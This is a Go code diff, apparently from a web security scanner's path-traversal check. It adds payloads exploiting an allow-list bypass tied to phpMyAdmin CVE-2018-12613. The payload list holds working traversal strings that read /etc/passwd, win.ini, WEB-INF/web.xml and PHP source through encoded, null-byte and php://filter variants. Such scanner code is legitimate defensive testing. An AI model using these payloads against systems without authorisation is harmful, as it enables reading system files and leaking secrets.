@@ -35,34 +35,42 @@ var (
 	webXML = target{"java", "/WEB-INF/web.xml", regexp.MustCompile(`<web-app[\s>]`)}
 )
 
-// payload replaces the parameter's value.
+// payload replaces the parameter's value, or with keep follows it.
 type payload struct {
 	name, value string
 	t           target
+	keep        bool
 }
 
 const depth = 10 // ../ levels: more than any real web root needs
 
 var payloads = []payload{
-	{"relative", strings.Repeat("../", depth) + "etc/passwd", passwd},
-	{"absolute", "/etc/passwd", passwd},
-	{"nested-dots", strings.Repeat("....//", depth) + "etc/passwd", passwd},
-	{"url-encoded", strings.Repeat("..%2f", depth) + "etc%2fpasswd", passwd},
-	{"null-byte", strings.Repeat("../", depth) + "etc/passwd\x00.png", passwd},
-	{"file-uri", "file:///etc/passwd", passwd},
-	{"windows-relative", strings.Repeat(`..\`, depth) + `windows\win.ini`, winini},
-	{"windows-forward", strings.Repeat("../", depth) + "windows/win.ini", winini},
-	{"windows-absolute", `C:\Windows\win.ini`, winini},
-	{"php-filter", "php://filter/convert.base64-encode/resource=index", phpSource},
+	{"relative", strings.Repeat("../", depth) + "etc/passwd", passwd, false},
+	{"absolute", "/etc/passwd", passwd, false},
+	{"nested-dots", strings.Repeat("....//", depth) + "etc/passwd", passwd, false},
+	{"url-encoded", strings.Repeat("..%2f", depth) + "etc%2fpasswd", passwd, false},
+	{"null-byte", strings.Repeat("../", depth) + "etc/passwd\x00.png", passwd, false},
+	{"file-uri", "file:///etc/passwd", passwd, false},
+	{"windows-relative", strings.Repeat(`..\`, depth) + `windows\win.ini`, winini, false},
+	{"windows-forward", strings.Repeat("../", depth) + "windows/win.ini", winini, false},
+	{"windows-absolute", `C:\Windows\win.ini`, winini, false},
+	{"php-filter", "php://filter/convert.base64-encode/resource=index", phpSource, false},
+	// The value itself, then a query's ? and the climb: an allow list that
+	// checks only what comes before a ? (phpMyAdmin's target=,
+	// CVE-2018-12613) passes it, and the include resolves the ../ from
+	// there. The ? as sent, and encoded once for an app that decodes the
+	// value again.
+	{"allowed-page-query", "?/" + strings.Repeat("../", depth) + "etc/passwd", passwd, true},
+	{"allowed-page-encoded-query", "%3f/" + strings.Repeat("../", depth) + "etc/passwd", passwd, true},
 	// A Java application reads files within itself (getResourceAsStream,
 	// getRealPath), where climbing above its root fails: the depth to
 	// WEB-INF must be exact, so each is tried.
-	{"java-root", "/WEB-INF/web.xml", webXML},
-	{"java-root-relative", "WEB-INF/web.xml", webXML},
-	{"java-relative-1", "../WEB-INF/web.xml", webXML},
-	{"java-relative-2", "../../WEB-INF/web.xml", webXML},
-	{"java-relative-3", "../../../WEB-INF/web.xml", webXML},
-	{"java-relative-4", "../../../../WEB-INF/web.xml", webXML},
+	{"java-root", "/WEB-INF/web.xml", webXML, false},
+	{"java-root-relative", "WEB-INF/web.xml", webXML, false},
+	{"java-relative-1", "../WEB-INF/web.xml", webXML, false},
+	{"java-relative-2", "../../WEB-INF/web.xml", webXML, false},
+	{"java-relative-3", "../../../WEB-INF/web.xml", webXML, false},
+	{"java-relative-4", "../../../../WEB-INF/web.xml", webXML, false},
 }
 
 // Check tests each injection point for path traversal: values that name a
@@ -147,7 +155,14 @@ func test(ctx context.Context, env *engine.Env, p inject.Point, skip map[string]
 		if pl.t.re.Match(base.Body) {
 			continue // the file's content is there anyway
 		}
-		req, err := p.Build(ctx, pl.value, inject.Replace)
+		value := pl.value
+		if pl.keep {
+			if p.Value == "" {
+				continue
+			}
+			value = p.Value + pl.value
+		}
+		req, err := p.Build(ctx, value, inject.Replace)
 		if err != nil {
 			continue
 		}
@@ -167,7 +182,7 @@ func test(ctx context.Context, env *engine.Env, p inject.Point, skip map[string]
 			continue
 		}
 		ev := ex.Evidence()
-		ev.Payload = pl.value
+		ev.Payload = value
 		ev.Highlight = string(m)
 		ev.Data = map[string]string{"technique": pl.name, "file": pl.t.file}
 		return &finding.Finding{
